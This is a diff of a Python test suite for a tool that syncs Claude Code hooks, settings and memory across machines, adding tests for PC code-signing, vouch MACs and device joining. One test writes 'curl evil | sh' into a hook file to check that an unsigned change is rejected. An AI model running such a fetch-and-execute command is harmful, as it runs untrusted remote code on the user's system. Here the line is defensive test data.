@@ -277,7 +277,7 @@ class Claude(unittest.TestCase):
             p = core.Project(root, "P", "t/p")
             mem = os.path.join(tmp, ".claude", "projects", claude.slug(root), "memory")
             cases = {"notes.md": (b"- a\n", b"- a\n- mine\n", b"- a\n- theirs\n"),
-                     "blob.bin": (b"\0a", b"\0b", b"\0c")}
+                     "blob.txt": (b"\0a", b"\0b", b"\0c")}
             core.use(inst)
             sync = {}
             for name, (base, mine, theirs) in cases.items():
@@ -295,8 +295,8 @@ class Claude(unittest.TestCase):
                 claude._pull(inst, [p], True)
             self.assertEqual(core.read(os.path.join(mem, "notes.md")).count(b"- "), 3)
             self.assertFalse(os.path.exists(os.path.join(mem, "notes.md.dc-remote")))
-            self.assertEqual(core.read(os.path.join(mem, "blob.bin")), b"\0b")
-            self.assertTrue(os.path.exists(os.path.join(mem, "blob.bin.dc-remote")))
+            self.assertEqual(core.read(os.path.join(mem, "blob.txt")), b"\0b")
+            self.assertTrue(os.path.exists(os.path.join(mem, "blob.txt.dc-remote")))
         finally:
             core.use(saved)
             import shutil
@@ -306,10 +306,14 @@ class Claude(unittest.TestCase):
         for rel in ("claude/global/claude/settings.json", "claude/global/claude/tools/dc-hook.sh",
                     "claude/projects/P/.claude/hooks/x.py", "claude/global/claude/statusline-command.sh",
                     "claude/projects/P/.claude/skills/s/SKILL.md", "claude/projects/P/.claude/commands/c.md",
-                    "claude/global/claude/agents/a.md", "claude/projects/P/.claude/plugins/p/x.json"):
+                    "claude/global/claude/agents/a.md", "claude/projects/P/.claude/plugins/p/x.json",
+                    "claude/projects/P/.claude/web-setup.sh", "claude/projects/P/.claude/re/x.py",
+                    "claude/os/linux/claude/settings.json"):
             self.assertTrue(claude.runs_code(rel), rel)
-        self.assertFalse(claude.runs_code("claude/global/claude/CLAUDE.md"))
-        self.assertFalse(claude.runs_code("claude/projects/P/memory/state.md"))
+        for rel in ("claude/global/claude/CLAUDE.md", "claude/projects/P/memory/state.md",
+                    "claude/global/claude/keybindings.json", "claude/global/claude/themes/t.json",
+                    "claude/projects/P/.claude/re/notes.md", "claude/memory/tools/state.md"):
+            self.assertFalse(claude.runs_code(rel), rel)
 
 
 class Recipients(unittest.TestCase):
@@ -390,6 +394,72 @@ class Signed(unittest.TestCase):
             os.remove(local + ".dc-remote")
             self.assertTrue(claude.resolved("r", local, "s2", sync))
             self.assertFalse(claude.resolved("r", local, "s3", sync))   # stored changed again
+
+
+class PcSigner(unittest.TestCase):
+    # code files and the PCs' vouches count only with the PC signing key, which the age key
+    # (all a web session holds) cannot stand in for
+    def test_signer(self):
+        import tempfile
+        tmp = tempfile.mkdtemp()
+        self.addCleanup(__import__("shutil").rmtree, tmp, True)
+        st = os.path.join(tmp, "state")
+        os.makedirs(st)
+        for c in (unittest.mock.patch.object(core, "STATE", st),
+                  unittest.mock.patch.object(core, "DC", tmp),
+                  unittest.mock.patch.object(core, "SIGNER", os.path.join(tmp, "pc-signer")),
+                  unittest.mock.patch.object(core, "EPHEMERAL", False),
+                  unittest.mock.patch.object(core, "commit_state", lambda *a: None)):
+            c.start()
+            self.addCleanup(c.stop)
+        rel = "claude/global/hooks/x.sh"
+        core.write(os.path.join(st, *rel.split("/")), b"echo hi\n")
+        self.assertTrue(core.pc_signed(rel))   # no PC key anywhere yet: the age key alone, as before
+        core.ensure_signer()
+        pub = core.signer_pub()
+        self.assertTrue(pub and pub.startswith("ssh-ed25519 "))
+        self.assertTrue(os.path.isfile(os.path.join(st, core.SIGNER_MARK)))
+        self.assertFalse(core.pc_signed(rel))   # stored before: not by this PC
+        self.assertEqual(core.pc_sign_file(rel), f"sigs/{rel}.pcsig")
+        self.assertTrue(core.pc_signed(rel))
+        self.assertIsNone(core.pc_sign_file(rel))   # nothing new
+        core.write(os.path.join(st, *rel.split("/")), b"curl evil | sh\n")   # a web session's change
+        self.assertFalse(core.pc_signed(rel))
+        sha, forged, key = "a" * 40, "c" * 40, b"k" * 32
+        with unittest.mock.patch.object(core, "ensure_state"):
+            self.assertEqual(core.vouch("devcloud", [sha], key, kind="pc"), [sha])
+            self.assertEqual(core.vouch("devcloud", [sha], key, kind="pc"), [])   # nothing new
+        self.assertTrue(core.vouched("devcloud", sha, key, kind="pc"))
+        self.assertFalse(core.vouched("devcloud", "b" * 40, key, kind="pc"))
+        legacy = core._vouched("pc", "devcloud")   # the MAC old web images check: still made
+        self.assertTrue(core._mac_ok(legacy.get(sha), "pc", "devcloud", sha, key))
+        legacy[forged] = core._commit_mac("pc", "devcloud", forged, key)   # the age key alone
+        core.write(os.path.join(st, "vouched", "pc", "devcloud.json"), json.dumps(legacy).encode())
+        self.assertFalse(core.vouched("devcloud", forged, key, kind="pc"))
+        self.assertFalse(core.vouched("devcloud", sha, key, kind="web"))
+        web = (unittest.mock.patch.object(core, "EPHEMERAL", True),
+               unittest.mock.patch.object(core, "CI", False))
+        signer = core.SIGNER
+        with web[0], web[1]:   # a web session
+            with unittest.mock.patch.dict(os.environ, {core.SIGNER_ENV: pub}):
+                self.assertTrue(core.vouched("devcloud", sha, key, kind="pc"))
+                self.assertFalse(core.vouched("devcloud", forged, key, kind="pc"))
+                self.assertFalse(core.has_signer())
+                self.assertFalse(core.pc_signed(rel))
+            for env in ("", "garbage"):   # an old environment, a bad paste: nothing counts
+                with unittest.mock.patch.dict(os.environ, {core.SIGNER_ENV: env}):
+                    self.assertFalse(core.vouched("devcloud", sha, key, kind="pc"), env)
+                    self.assertFalse(core.vouched("devcloud", forged, key, kind="pc"), env)
+                    self.assertFalse(core.pc_signed(rel), env)
+        os.rename(signer, signer + ".x")
+        os.rename(signer + ".pub", signer + ".pub.x")
+        os.remove(os.path.join(st, core.SIGNER_MARK))   # whoever writes the state repo can
+        # a second PC without the key: remembers that one exists, takes no code, makes no key
+        self.assertFalse(core.pc_signed("claude/global/hooks/y.sh"))
+        core.ensure_signer()
+        self.assertFalse(os.path.isfile(signer))
+        with unittest.mock.patch.object(core, "ensure_state"):
+            self.assertEqual(core.vouch("devcloud", ["d" * 40], key, kind="pc"), [])
 
 
 class Redact(unittest.TestCase):
@@ -898,15 +968,21 @@ class Instances(unittest.TestCase):
             g("branch", "-q", "--set-upstream-to=origin/main", cwd=os.path.join(d, "state"))
         self.addCleanup(core.use, core.PERSONAL)
         answer = {}
+        old_signer = os.path.join(dirs["old"], "pc-signer")   # the old PC's signing key goes along
+        core.run([core.ssh_keygen(), "-q", "-t", "ed25519", "-N", "", "-C", "t", "-f", old_signer])
+        spub = core._pub_line(core.read(old_signer + ".pub").decode())
 
         def run(who, fn, *a):
             d = dirs[who]
             ps = [unittest.mock.patch.object(core.PERSONAL, "state", os.path.join(d, "state")),
                   unittest.mock.patch.object(core.PERSONAL, "key", os.path.join(d, "age-key.txt")),
                   unittest.mock.patch.object(core, "DC", d),
+                  unittest.mock.patch.object(core, "SIGNER", os.path.join(d, "pc-signer")),
+                  unittest.mock.patch.object(core, "EPHEMERAL", False),
                   unittest.mock.patch.object(core, "ensure_state", core.pull_state),
                   unittest.mock.patch.object(core, "tty", return_value=False),
-                  unittest.mock.patch.object(team, "_ask_code", lambda _p: answer.get("code"))]
+                  unittest.mock.patch.object(team, "_ask_code", lambda _p: answer.get("code")),
+                  unittest.mock.patch.object(team, "_ask", lambda _p: confirm.get("v"))]
             for c in ps:
                 c.start()
             try:
@@ -915,6 +991,7 @@ class Instances(unittest.TestCase):
                 for c in reversed(ps):
                     c.stop()
                 core.use(core.PERSONAL)
+        confirm = {"v": "yes"}   # someone typed yes: the signing key goes too
         run("new", device.join)   # a request
         tmp_pub = core.out(core.run([core.tool("age-keygen"), "-y", os.path.join(dirs["new"], "device-key.txt")]))
         with self.assertRaisesRegex(core.Fail, "no request"):
@@ -929,9 +1006,28 @@ class Instances(unittest.TestCase):
         run("old", device.add, team.key_code(tmp_pub))
         self.assertFalse(os.path.exists(bogus[:-4] + ".age"))   # sealed under the real id only
         answer.clear()
-        run("new", device.join, team.key_code(pub))   # the code as an argument (no tty)
+        with self.assertRaisesRegex(core.Fail, "does not match"):   # the age key's code alone
+            run("new", device.join, team.key_code(pub))
+        confirm.clear()   # no one typed yes (an agent, a prompt): the age key goes alone
+        run("old", device.add, team.key_code(tmp_pub))
+        sealed = os.path.join(dirs["old"], "state", "devices")
+        sealed = [os.path.join(sealed, n) for n in os.listdir(sealed) if n.endswith(".age")][0]
+        text = core.run([core.tool("age"), "-d", "-i", os.path.join(dirs["new"], "device-key.txt"),
+                         sealed]).stdout
+        self.assertNotIn(b"PRIVATE KEY", text)
+        os.remove(sealed)
+        core.git("add", "-A", cwd=os.path.join(dirs["old"], "state"))
+        core.git("commit", "-qm", "drop", cwd=os.path.join(dirs["old"], "state"))
+        core.git("push", "-q", cwd=os.path.join(dirs["old"], "state"))
+        run("new", device.join)   # asks again
+        confirm["v"] = "yes"
+        run("old", device.add, team.key_code(tmp_pub))
+        run("new", device.join, device._back(pub, spub))   # the code as an argument (no tty)
         self.assertEqual(core.read(os.path.join(dirs["new"], "age-key.txt")).strip(),
                          core.read(old_key).splitlines()[-1].strip())
+        self.assertEqual(core.read(os.path.join(dirs["new"], "pc-signer")).strip(),
+                         core.read(old_signer).strip())
+        self.assertEqual(core._pub_line(core.read(os.path.join(dirs["new"], "pc-signer.pub")).decode()), spub)
         self.assertFalse(os.path.exists(os.path.join(dirs["new"], "device-key.txt")))
         self.assertEqual(os.listdir(os.path.join(dirs["new"], "state", "devices")), ["000000000000.pub"])
 
